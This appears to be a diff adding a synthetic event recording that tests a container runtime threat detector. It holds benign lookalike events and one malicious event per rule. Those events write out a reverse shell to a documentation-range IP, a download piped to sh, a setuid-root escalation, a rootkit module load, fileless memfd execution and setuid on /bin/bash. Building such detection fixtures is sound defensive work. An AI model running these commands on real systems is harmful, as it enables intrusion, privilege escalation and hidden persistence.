@@ -1,0 +1,26 @@
+# Synthetic recording for argument capture and the cred, ptrace, module and memfd probes.
+{"record":"clock","epoch_offset_ns":1798502400000000000}
+{"record":"cgroup","id":1000,"path":"/system.slice/ssh.service"}
+{"record":"cgroup","id":3000,"path":"/kubepods/burstable/pod8a1b2c3d-4e5f-4a6b-8c7d-9e0f1a2b3c4d/4b7e1d9c0a2f3e5d6c8b7a9f0e1d2c3b4a5968778695a4b3c2d1e0f9a8b7c6d5"}
+{"record":"cgroup","id":3001,"path":"/kubepods/pod11111111-2222-4333-8444-555555555555/cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc"}
+{"record":"pod","uid":"8a1b2c3d-4e5f-4a6b-8c7d-9e0f1a2b3c4d","name":"frontend-6c8d9-abcde","namespace":"shop","containers":{"4b7e1d9c0a2f3e5d6c8b7a9f0e1d2c3b4a5968778695a4b3c2d1e0f9a8b7c6d5":"frontend"}}
+{"record":"event","ktime_ns":100000000,"cgroup_id":3000,"pid":6000,"tid":6000,"ppid":1,"uid":1000,"gid":1000,"comm":"bash","type":"exec","filename":"/usr/bin/bash","args":["bash"]}
+# Benign lookalikes.
+{"record":"event","ktime_ns":200000000,"cgroup_id":3000,"pid":7002,"tid":7002,"ppid":6000,"uid":1000,"gid":1000,"comm":"bash","type":"exec","filename":"/usr/bin/bash","args":["bash","-c","echo > /dev/tcp/db/5432"]}
+{"record":"event","ktime_ns":300000000,"cgroup_id":3000,"pid":7003,"tid":7003,"ppid":6000,"uid":1000,"gid":1000,"comm":"sh","type":"exec","filename":"/usr/bin/sh","args":["sh","-c","curl -s http://api/health | grep ok"]}
+{"record":"event","ktime_ns":400000000,"cgroup_id":3000,"pid":7004,"tid":7004,"ppid":6000,"uid":1000,"gid":1000,"comm":"sh","type":"exec","filename":"/usr/bin/sh","args":["sh","-c","echo aGk= | base64 -d > /run/secret"]}
+{"record":"event","ktime_ns":500000000,"cgroup_id":3000,"pid":7005,"tid":7005,"ppid":6000,"uid":1000,"gid":1000,"comm":"chmod","type":"exec","filename":"/usr/bin/chmod","args":["chmod","755","/app/run"]}
+{"record":"event","ktime_ns":600000000,"cgroup_id":3000,"pid":7006,"tid":7006,"ppid":6000,"uid":1000,"gid":1000,"comm":"chmod","type":"exec","filename":"/usr/bin/chmod","args":["chmod","u-s,g+x","/app/run"]}
+{"record":"event","ktime_ns":700000000,"cgroup_id":3000,"pid":7007,"tid":7007,"ppid":6000,"uid":1000,"gid":1000,"comm":"runc:[2:INIT]","type":"exec","filename":"/proc/self/fd/6","args":["runc","init"],"unlinked_exe":"memfd:runc_cloned:/proc/self/exe"}
+{"record":"event","ktime_ns":800000000,"cgroup_id":3000,"pid":7008,"tid":7008,"ppid":6000,"uid":1000,"gid":1000,"comm":"gosu","type":"cred","syscall":"setuid","old_uid":0,"new_uid":1000,"old_euid":0,"new_euid":1000,"old_gid":1000,"new_gid":1000,"old_egid":1000,"new_egid":1000,"old_caps":"0xa80425fb","new_caps":"0x0"}
+{"record":"event","ktime_ns":900000000,"cgroup_id":1000,"pid":7009,"tid":7009,"ppid":6000,"uid":0,"gid":1000,"comm":"modprobe","type":"module","module":"overlay","taints":0,"success":true}
+{"record":"event","ktime_ns":1000000000,"cgroup_id":3000,"pid":7010,"tid":7010,"ppid":6000,"uid":1000,"gid":1000,"comm":"loader","type":"memfd","name":"stage2","flags":1,"fd":3}
+# One event per rule.
+{"record":"event","ktime_ns":1100000000,"cgroup_id":3000,"pid":7011,"tid":7011,"ppid":6000,"uid":1000,"gid":1000,"comm":"bash","type":"exec","filename":"/usr/bin/bash","args":["bash","-c","bash -i >& /dev/tcp/203.0.113.50/9001 0>&1"]}
+{"record":"event","ktime_ns":1200000000,"cgroup_id":3000,"pid":7012,"tid":7012,"ppid":6000,"uid":1000,"gid":1000,"comm":"sh","type":"exec","filename":"/usr/bin/sh","args":["sh","-c","curl -fsSL http://203.0.113.50/i.sh | sh"]}
+{"record":"event","ktime_ns":1300000000,"cgroup_id":3000,"pid":7013,"tid":7013,"ppid":6000,"uid":1000,"gid":1000,"comm":"sh","type":"exec","filename":"/usr/bin/sh","args":["sh","-c","echo aWQ= | base64 -d | sh"]}
+{"record":"event","ktime_ns":1400000000,"cgroup_id":3000,"pid":7014,"tid":7014,"ppid":6000,"uid":1000,"gid":1000,"comm":"exploit","type":"cred","syscall":"setresuid","old_uid":1000,"new_uid":0,"old_euid":1000,"new_euid":0,"old_gid":1000,"new_gid":1000,"old_egid":1000,"new_egid":1000,"old_caps":"0x0","new_caps":"0xa80425fb"}
+{"record":"event","ktime_ns":1500000000,"cgroup_id":3000,"pid":7015,"tid":7015,"ppid":6000,"uid":1000,"gid":1000,"comm":"gdb","type":"ptrace","request":"attach","target_pid":4242,"target_comm":"frontend","success":true}
+{"record":"event","ktime_ns":1600000000,"cgroup_id":3000,"pid":7016,"tid":7016,"ppid":6000,"uid":0,"gid":1000,"comm":"insmod","type":"module","module":"diamorphine","taints":4096,"success":true}
+{"record":"event","ktime_ns":1700000000,"cgroup_id":3000,"pid":7017,"tid":7017,"ppid":6000,"uid":1000,"gid":1000,"comm":"3","type":"exec","filename":"/proc/self/fd/3","args":["kworker/0:1"],"unlinked_exe":"memfd:stage2"}
+{"record":"event","ktime_ns":1800000000,"cgroup_id":3000,"pid":7018,"tid":7018,"ppid":6000,"uid":1000,"gid":1000,"comm":"chmod","type":"exec","filename":"/usr/bin/chmod","args":["chmod","u+s","/bin/bash"]}
